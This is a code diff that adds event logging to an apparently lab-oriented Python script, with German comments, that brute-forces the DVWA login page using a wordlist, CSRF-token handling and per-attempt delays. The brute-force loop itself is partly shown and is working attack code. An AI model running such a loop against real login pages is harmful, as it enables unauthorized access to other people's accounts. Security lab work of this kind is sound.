@@ -12,6 +12,12 @@ import time
 import requests
 from bs4 import BeautifulSoup
 
+try:
+    from lab_events import log_event
+except Exception:  # Logging ist optional, darf das Skript nie brechen.
+    def log_event(*args, **kwargs):
+        return {}
+
 
 def get_csrf_token(session: requests.Session, url: str) -> str:
     response = session.get(url)
@@ -42,6 +48,9 @@ def bruteforce(base_url: str, username: str, wordlist_path: str, delay: float = 
     with open(wordlist_path, "r", encoding="utf-8") as f:
         passwords = [line.strip() for line in f if line.strip()]
 
+    log_event("dvwa-bruteforce", "start", target=base_url,
+              result=f"{len(passwords)} Passwoerter", attack_type="web-bruteforce")
+
     with requests.Session() as session:
         # Initialer Login, um Session + CSRF-Token zu bekommen, bevor das Security-Level gesetzt wird.
         token = get_csrf_token(session, f"{base_url}/login.php")
@@ -54,11 +63,16 @@ def bruteforce(base_url: str, username: str, wordlist_path: str, delay: float = 
         for password in passwords:
             if try_login(session, base_url, username, password):
                 print(f"Erfolg! Passwort: {password}")
+                log_event("dvwa-bruteforce", "bruteforce", target=base_url,
+                          result=f"Passwort gefunden fuer {username}", status="success",
+                          attack_type="web-bruteforce", hits=1)
                 return password
             print(f"Fehlgeschlagen: {password}")
             time.sleep(delay)
 
     print("Kein Treffer in der Wordlist.")
+    log_event("dvwa-bruteforce", "bruteforce", target=base_url,
+              result="kein Treffer", status="fail", attack_type="web-bruteforce", hits=0)
     return None
 
 
